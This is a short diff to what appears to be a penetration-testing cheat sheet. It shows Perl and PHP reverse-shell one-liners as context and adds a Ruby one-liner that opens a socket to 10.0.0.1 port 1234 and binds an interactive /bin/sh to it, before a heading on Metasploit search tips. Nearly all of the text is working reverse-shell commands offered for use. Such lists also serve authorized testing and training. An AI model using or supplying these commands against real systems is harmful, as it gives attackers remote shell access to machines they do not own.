@@ -11,7 +11,10 @@ perl -e 'use Socket;$i="10.0.0.1";$p=1234;socket(S,PF_INET,SOCK_STREAM,getprotob
 ```
 php -r '$sock=fsockopen("10.0.0.1",1234);exec("/bin/sh -i <&3 >&3 2>&3");'
 ```
-
+* Ruby
+```
+ruby -rsocket -e'f=TCPSocket.open("10.0.0.1",1234).to_i;exec sprintf("/bin/sh -i <&%d >&%d 2>&%d",f,f,f)'
+```
 
 __Metasploit search tips__
 * "search help"
